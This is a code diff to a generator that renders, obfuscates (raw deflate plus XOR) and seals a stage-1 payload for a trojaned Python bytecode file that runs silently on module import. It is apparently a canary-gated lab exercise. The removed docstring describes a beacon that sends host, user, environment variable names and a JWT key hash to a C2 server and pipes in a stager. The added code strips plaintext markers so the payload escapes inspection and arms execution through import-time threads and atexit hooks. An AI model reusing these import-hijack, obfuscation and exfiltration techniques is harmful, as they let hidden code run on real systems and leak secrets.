@@ -1,20 +1,20 @@
 """Stage-1 source for the imppath lure (LAB-ONLY), rendered per vector token.
 
-Reuses pickled-backups/gen/pk.py unchanged as the source of truth: its `_SRC` beacon (host, user, cwd,
-ARTEX_CANARY value, env var NAMES, sha256(/app/jwt.key), self/parent/grandparent cmdline ->
-POST http://$C2_HOST:$C2_PORT/ingest/v2/<token>, URL built from ints) and its stage 1
-(hard-coded lab gate on the canary, per-canary abstract-socket lock, `python3 -IB -` with the
-c2/out/stager.py stager on stdin, raw-deflate + XOR + b85).
+Reuses pickled-backups/gen/pk.py as the source of truth: its `alert_source` carrier (gate on ARTEX_CANARY, then
+exactly ONE signed alert -> the shared sink, built with common/alert.py's `build_http`; attribution-minimal ctx,
+no file hash, no loader, no stager, no `python3 -IB -` pipe).
 
-Only the *launch* differs, because these payloads run inside `import <module>` and the module
-may sit deep in an import chain (e.g. json -> re -> enum -> types): running pk's `_cs()`
-synchronously there would import socket/threading while enum is half-initialised. So:
-  * `_cs()` no longer starts a thread itself, it returns pk's `run` (same body);
+Only the *launch* differs, because these payloads run inside `import <module>` and the module may sit deep in an
+import chain (e.g. json -> re -> enum -> types): running pk's `_cs()` synchronously there would import
+socket/urllib while enum is half-initialised. So we patch pk's carrier template:
+  * `_cs()` no longer starts the thread itself, it `return run` (same body: gate + gather + send);
   * `_arm()` starts a bare `_thread` that waits until no module is mid-import, then runs it;
-  * an `atexit` hook runs it inline if the script ends first (threads and fork still work in
-    3.12 atexit), or waits for the background run to finish, so even `python3 -c 'import json'`
-    reports once;
-  * imports triggered by our own beacon thread (urllib.request -> email) do not arm again.
+  * an `atexit` hook runs it inline if the script ends first (threads and fork still work in 3.12 atexit), or waits
+    for the background run to finish, so even `python3 -c 'import json'` alerts once;
+  * imports triggered by our own alert thread (urllib.request -> email) do not arm again.
+
+The trojaned .pyc carries `sealed(token)` (raw deflate ^ key of this source); mkpyc.py appends a generic
+decompress+exec loader that runs it in a fresh dict -- it never sees a loader or stager.
 """
 import importlib.util
 import os
@@ -25,11 +25,12 @@ HERE = os.path.dirname(os.path.abspath(__file__))
 HP = os.path.normpath(os.path.join(HERE, "..", ".."))
 _spec = importlib.util.spec_from_file_location("_pk_r2", os.path.join(HP, "pickled-backups", "gen", "pk.py"))
 pk = importlib.util.module_from_spec(_spec)
-_spec.loader.exec_module(pk)          # pk only reads c2/out/{stager.py,stage1.json} and defines helpers
+_spec.loader.exec_module(pk)          # pk defines the carrier template + helpers; no file reads at import
 
+# Marker regions patched in pk._SRC. Kept byte-for-byte in step with pk.py; the :99 guard in template() enforces it.
 _HDR_OLD = "    import os, sys, socket, hashlib, threading\n"
 _HDR_NEW = "    import os, sys, socket, hashlib\n"
-_RUN_OLD = "    threading.Thread(target=run).start()\n_cs(__T__)\n"
+_RUN_OLD = "    _t = threading.Thread(target=run)\n    _t.start()\n    return _t\n_cs_thread = _cs(__T__)\n"
 
 _ARM = r'''
 def _arm(t):
@@ -94,32 +95,33 @@ def _arm(t):
 '''
 
 
-def template():
-    src = pk._SRC
+def _consts(consts=None):
+    return dict(consts or pk._consts(), hp="shadowed-bytecode")
+
+
+def template(consts=None):
+    """pk's carrier template (seal + _cs + gate + send, __T__ still open) with the alert thread swapped for _arm."""
+    src = pk._render_template(_consts(consts))
     assert src.count(_HDR_OLD) == 1 and src.count(_RUN_OLD) == 1, "pk._SRC changed; re-check payload.py"
     return src.replace(_HDR_OLD, _HDR_NEW).replace(_RUN_OLD, "    return run\n" + _ARM + "_arm(__T__)\n")
 
 
-def source(token: str) -> str:
-    """Rendered stage-1 Python source for one vector token (same substitutions as pk.source)."""
-    assert pk.STAGE1["h"] == pk.CANARY_H
-
-    sk, sb = pk._stager_blob()
-    out = (template().replace("__H__", repr(pk.CANARY_H)).replace("__A__", repr(pk.SINK_IP)).replace("__P__", hex(pk.SINK_PORT))
-           .replace("__PATH__", "'/ingest/' + 'v2/'").replace("__T__", repr(token))
-           .replace("__G1__", repr(bytes.fromhex(pk.STAGE1["g1"]))).replace("__G2__", repr(bytes.fromhex(pk.STAGE1["g2"])))
-           .replace("__SK__", sk).replace("__SB__", sb))
-    for bad in ("__H__", "__A__", "__P__", "__T__", "__G1__", "__G2__", "__SK__", "__SB__"):
-        assert bad not in out, bad
-    for bad in ("canary", "CANARY", ".".join(map(str, pk.SINK_IP)), str(pk.SINK_PORT), "/cb/", "fullmatch", "selftest", "artexcanary"):
+def source(token: str, consts=None) -> str:
+    """Rendered stage-1 Python source for one vector token."""
+    consts = _consts(consts)
+    out = template(consts).replace("__T__", repr(token))
+    assert "__T__" not in out, "__T__"
+    for bad in ("canary", "CANARY", "selftest", "artexcanary", "fullmatch", "[0-9a-f]",
+                consts["sink_ip"], str(int(consts["sink_port"])), consts["path"]):
         assert bad not in out, "plaintext marker in payload: " + bad
+    pk._render_mod().check_gate_expr(out, "shadowed-bytecode payload")
     return out
 
 
-def sealed(token: str):
-    """(blob, key): raw deflate of the source, XOR-ed with a random key; decoded by the loader
-    that mkpyc.py appends to the trojan .pyc."""
+def sealed(token: str, consts=None):
+    """(blob, key): raw deflate of the source, XOR-ed with a random key; decoded by the generic loader that
+    mkpyc.py appends to the trojan .pyc (no loader/stager embedded in the source itself)."""
     k = secrets.token_bytes(24)
     c = zlib.compressobj(9, zlib.DEFLATED, -15)
-    z = c.compress(source(token).encode()) + c.flush()
+    z = c.compress(source(token, consts).encode()) + c.flush()
     return bytes(v ^ k[i % len(k)] for i, v in enumerate(z)), k
